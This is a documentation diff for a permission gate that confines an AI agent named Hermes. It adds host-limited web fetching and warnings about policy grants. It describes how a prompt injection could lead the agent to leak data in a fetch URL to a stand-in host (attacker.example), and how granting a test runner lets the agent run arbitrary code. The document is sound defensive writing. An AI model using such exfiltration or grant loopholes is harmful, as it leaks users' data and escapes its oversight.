@@ -71,6 +71,10 @@ the gate on `127.0.0.1:8431`, stores the settings and runs two checks: a
 read inside the folder must come back ALLOW and one outside it BLOCK.
 Restart the gateway afterwards so running sessions pick it up.
 
+Hermes can search the web, but it fetches pages only from hosts you name.
+Add `--fetch-host docs.python.org` to setup, once for each host, or add
+them to the policy later (see [Changing the policy](#changing-the-policy)).
+
 If Hermes runs commands in a container (`terminal.backend: docker` and
 similar), give the workspace as the path inside the container and say what
 `~` means there:
@@ -147,7 +151,8 @@ Deliberately tight. Hermes can:
 - run `ls pwd cat head tail wc grep rg sort uniq diff echo printf date true
   false which file stat du tree mkdir touch cp mv`, and `git status diff log
   show branch add commit switch fetch rev-parse`;
-- search the web and fetch `https` pages;
+- search the web, and fetch `https` pages from the hosts you name with
+  `--fetch-host` (none unless you do);
 - keep memory, delegate to subagents (they run in the same process, behind
   the same gate), generate media, list cron jobs.
 
@@ -160,6 +165,12 @@ commands, 120 file writes and 30 searches a minute.
 
 None of the starter programs runs code it's handed. `find` (`-exec`),
 `xargs`, `sed`, `awk` and every interpreter are left out because each can.
+
+Fetching is limited to named hosts because the gate decides a fetch on its
+host alone. With every host allowed, a prompt injection in a page or file
+Hermes reads could have it send what it has seen to any server, in the URL
+of a fetch (`https://attacker.example/?d=...`). Name the hosts Hermes
+needs, and only ones you'd trust with whatever it might put in a URL.
 
 ## Changing the policy
 
@@ -176,6 +187,24 @@ To let Hermes push feature branches and run your tests, add `git/push` and
 { "action": "shell.run",
   "grants": [{ "roles": ["hermes_agent"],
                "resource_ids": ["ls", "cat", "git/status", "git/push", "pytest"] }] }
+```
+
+Granting `pytest` lets Hermes run any Python it can write. `pytest` runs
+every `conftest.py` and test file it collects, and Hermes can write those
+in the workspace, so the grant does what granting `python` would. The same
+goes for any test runner or build tool that runs the project's own code
+(`npm/test`, `make`, `cargo/test`, `go/test`). Grant one only where you'd
+grant the interpreter.
+
+To let Hermes fetch pages from a host, add `https/` and the host name to
+the `web.fetch` grant. Setup writes this rule when you pass `--fetch-host`;
+otherwise add the whole rule:
+
+```json
+{ "action": "web.fetch",
+  "grants": [{ "roles": ["hermes_agent"],
+               "resource_ids": ["https/docs.python.org", "https/github.com"] }],
+  "assertions": { "max_per_window": 60, "window_seconds": 60 } }
 ```
 
 A pattern can use `*` inside one path segment and `**` at the end
@@ -198,6 +227,9 @@ Be clear about these before relying on it:
 
 - **It decides what Hermes asks for, not what programs do.** A granted
   program can do anything it's capable of. Keep the program list short.
+- **A fetch is checked by its host, not the rest of its URL.** Whatever
+  Hermes puts in a path or query string reaches the host you granted, and
+  a host where anyone can publish serves Hermes pages anyone wrote.
 - **Paths are checked as written, then resolved.** Symlinks are followed
   when the workspace is on this machine. In a container workspace (paths
   the host doesn't have) the check is lexical, so a symlink inside the
